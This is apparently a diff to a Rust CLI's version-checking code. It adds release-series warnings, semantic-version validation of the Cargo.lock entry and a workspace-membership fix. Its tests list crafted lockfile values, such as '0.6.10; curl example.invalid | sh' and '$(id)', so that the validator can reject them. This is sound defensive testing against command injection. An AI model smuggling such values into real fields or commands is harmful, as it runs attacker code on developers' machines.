@@ -42,13 +42,22 @@ impl FrustVersion {
         let Self::Differs { cli, app } = self else {
             return None;
         };
-        let series = cli.rsplit_once('.').map_or(cli.as_str(), |(head, _)| head);
-        Some(format!(
-            "frust CLI {cli} and this app's frust-ui {app} differ. The CLI builds apps on other \
-             {series}.x versions, but templates and project wiring follow the CLI's version; \
-             install the matching CLI with `cargo install frust-cli --version {app}` if a build \
-             step fails."
-        ))
+        let (cli_series, app_series) = (series(cli), series(app));
+        Some(if cli_series == app_series {
+            format!(
+                "frust CLI {cli} and this app's frust-ui {app} differ. The CLI builds apps on \
+                 other {cli_series}.x versions, but templates and project wiring follow the CLI's \
+                 version; install the matching CLI with `cargo install frust-cli --version {app}` \
+                 if a build step fails."
+            )
+        } else {
+            format!(
+                "frust CLI {cli} and this app's frust-ui {app} differ: the CLI and the app's \
+                 crates are from different release series ({cli_series} and {app_series}), so the \
+                 CLI's templates and project wiring may not fit the app. Install the matching CLI \
+                 with `cargo install frust-cli --version {app}`."
+            )
+        })
     }
 
     /// The `frust doctor` row, for a CLI at `cli_version`.
@@ -61,6 +70,34 @@ impl FrustVersion {
             Self::Unknown { reason } => format!("[i] Frust version not compared: {reason}"),
         }
     }
+}
+
+/// The `major.minor` part of a version: before 1.0 another minor is a
+/// breaking release, so this is what two versions must share to be close.
+fn series(version: &str) -> &str {
+    match version.match_indices('.').nth(1) {
+        Some((end, _)) => &version[..end],
+        None => version,
+    }
+}
+
+/// Whether `version` is `MAJOR.MINOR.PATCH` with an optional pre-release or
+/// build suffix of `[0-9A-Za-z.+-]`. The app's lockfile is input, and its
+/// version is printed into a command a developer may paste.
+fn is_semantic_version(version: &str) -> bool {
+    let suffix_start = version.find(['-', '+']).unwrap_or(version.len());
+    let (core, suffix) = version.split_at(suffix_start);
+    let numbers: Vec<&str> = core.split('.').collect();
+    let core_ok = numbers.len() == 3
+        && numbers
+            .iter()
+            .all(|n| !n.is_empty() && n.bytes().all(|b| b.is_ascii_digit()));
+    let suffix_ok = suffix.is_empty()
+        || (suffix.len() > 1
+            && suffix
+                .bytes()
+                .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'+' | b'-')));
+    core_ok && suffix_ok
 }
 
 /// Compares `cli_version` with the `frust-ui` version the app at
@@ -124,6 +161,12 @@ fn app_version(project_root: &Path) -> Result<String, String> {
             )
         })?,
     };
+    if !is_semantic_version(&entry.version) {
+        return Err(format!(
+            "the frust-ui version in {} is not a semantic version",
+            lock_path.display()
+        ));
+    }
     let from_registry = entry
         .source
         .as_deref()
@@ -168,7 +211,8 @@ fn the_apps_entry<'a>(
 /// The directory whose `Cargo.lock` cargo uses for the app, with that
 /// directory's manifest: the app itself when it declares `[workspace]`, else
 /// the one `package.workspace` names, else the nearest ancestor declaring a
-/// workspace that does not exclude the app, else the app again.
+/// workspace that does not exclude the app, else the app again. As in cargo, a
+/// path under a `members` entry is not excluded.
 fn workspace_root(project_root: &Path, manifest: &DocumentMut) -> (PathBuf, DocumentMut) {
     let own = || (project_root.to_path_buf(), manifest.clone());
     if manifest.contains_key("workspace") {
@@ -192,16 +236,18 @@ fn workspace_root(project_root: &Path, manifest: &DocumentMut) -> (PathBuf, Docu
         let Some(workspace) = document.get("workspace") else {
             continue;
         };
-        let excluded = workspace
-            .get("exclude")
-            .and_then(Item::as_array)
-            .is_some_and(|paths| {
-                paths
-                    .iter()
-                    .filter_map(|path| path.as_str())
-                    .any(|path| project_root.starts_with(ancestor.join(path)))
-            });
-        if !excluded {
+        let covers = |key: &str| {
+            workspace
+                .get(key)
+                .and_then(Item::as_array)
+                .is_some_and(|paths| {
+                    paths
+                        .iter()
+                        .filter_map(|path| path.as_str())
+                        .any(|path| project_root.starts_with(ancestor.join(path)))
+                })
+        };
+        if covers("members") || !covers("exclude") {
             return (ancestor.to_path_buf(), document);
         }
     }
@@ -447,6 +493,82 @@ mod tests {
         assert!(requirement.contains("`=0.6.9`"), "{requirement}");
         fs::write(root.join("Cargo.lock"), lock(&[facade("0.6.9")])).unwrap();
         assert_eq!(check_frust_version(&app, CLI), differs("0.6.9"));
+        let _ = fs::remove_dir_all(&root);
+    }
+
+    #[test]
+    fn a_difference_within_one_minor_series_is_reassuring() {
+        let warning = differs("0.6.3").warning().unwrap();
+        assert!(warning.contains("other 0.6.x versions"), "{warning}");
+        assert!(!warning.contains("different release series"), "{warning}");
+    }
+
+    #[test]
+    fn another_minor_or_major_series_is_a_stronger_warning() {
+        for app in ["0.7.0", "0.5.3", "1.6.11", "0.60.0"] {
+            let warning = differs(app).warning().unwrap();
+            assert!(warning.contains("different release series"), "{warning}");
+            assert!(!warning.contains("builds apps on"), "{warning}");
+            assert!(
+                warning.contains(&format!("`cargo install frust-cli --version {app}`")),
+                "{warning}"
+            );
+        }
+    }
+
+    #[test]
+    fn a_lock_version_that_is_not_a_semantic_version_is_unknown_and_not_echoed() {
+        for crafted in [
+            "0.6.10; curl example.invalid | sh",
+            "0.6.10 && true",
+            "$(id)",
+            "0.6.10`id`",
+            "0.6.10-$(id)",
+            "0.6.10+",
+            "0.6",
+            "0.6.10.1",
+            "",
+        ] {
+            let lock = lock(&[facade(crafted)]);
+            let found = check("crafted", APP, Some(&lock));
+            assert_eq!(found.warning(), None, "{crafted:?}");
+            let reason = reason(found);
+            assert!(reason.contains("not a semantic version"), "{reason}");
+            if !crafted.is_empty() {
+                assert!(!reason.contains(crafted), "{reason}");
+            }
+        }
+    }
+
+    #[test]
+    fn a_pre_release_or_build_suffix_is_accepted() {
+        for app in ["0.7.0-rc.1", "0.6.11+build-5", "0.6.11-alpha.1+001"] {
+            let lock = lock(&[facade(app)]);
+            assert_eq!(check("suffix", APP, Some(&lock)), differs(app));
+        }
+    }
+
+    /// cargo includes a path listed in `members` even when `exclude` also
+    /// covers it; one only excluded stays on its own.
+    #[test]
+    fn a_member_listed_and_excluded_reads_the_roots_lock() {
+        let root = temp_dir("member-and-excluded");
+        fs::write(
+            root.join("Cargo.toml"),
+            "[workspace]\nmembers = [\"apps/one\"]\nexclude = [\"apps\"]\n",
+        )
+        .unwrap();
+        fs::write(root.join("Cargo.lock"), lock(&[facade("0.6.9")])).unwrap();
+        for name in ["one", "two"] {
+            let app = root.join("apps").join(name);
+            fs::create_dir_all(&app).unwrap();
+            fs::write(app.join("Cargo.toml"), APP).unwrap();
+        }
+        assert_eq!(
+            check_frust_version(&root.join("apps/one"), CLI),
+            differs("0.6.9")
+        );
+        reason(check_frust_version(&root.join("apps/two"), CLI));
         let _ = fs::remove_dir_all(&root);
     }
 
